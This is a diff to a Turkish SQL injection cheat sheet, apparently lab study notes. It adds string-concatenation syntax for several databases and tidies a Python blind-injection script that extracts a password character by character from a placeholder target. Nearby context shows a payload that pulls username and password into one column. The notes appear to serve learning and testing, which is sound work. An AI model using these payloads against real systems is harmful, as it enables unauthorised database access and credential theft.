@@ -51,7 +51,8 @@ Sayfada `a` görünen kolon = string döndürebilir. Oracle'da `FROM dual` gerek
 |------|--------|
 | Oracle / PostgreSQL | `'foo'||'bar'` |
 | MSSQL | `'foo'+'bar'` |
-| MySQL | `CONCAT('foo','bar')` |
+| MySQL | `CONCAT('foo','bar')` (⚠️ `||` = OR, concat DEĞİL) |
+| SQLite | `'foo'||'bar'` |
 
 İki veriyi tek kolonda: `username||'~'||password`
 
@@ -119,6 +120,7 @@ Hiçbir in-band sinyal yoksa (asenkron sorgu) → VT'yi senin sunucuna istek att
 ## 10. Python blind extractor iskeleti
 ```python
 import requests, string
+
 URL = "https://TARGET/..."
 charset = string.ascii_lowercase + string.digits
 secret = ""
@@ -127,7 +129,9 @@ for pos in range(1, 40):
         payload = f"...SUBSTRING((SELECT password...),{pos},1)='{c}'--"
         r = requests.get(URL, params={"category": payload})
         if "WELCOME_MARKER" in r.text:
-            secret += c; print(secret); break
+            secret += c
+            print(secret)
+            break
     else:
         break
 ```
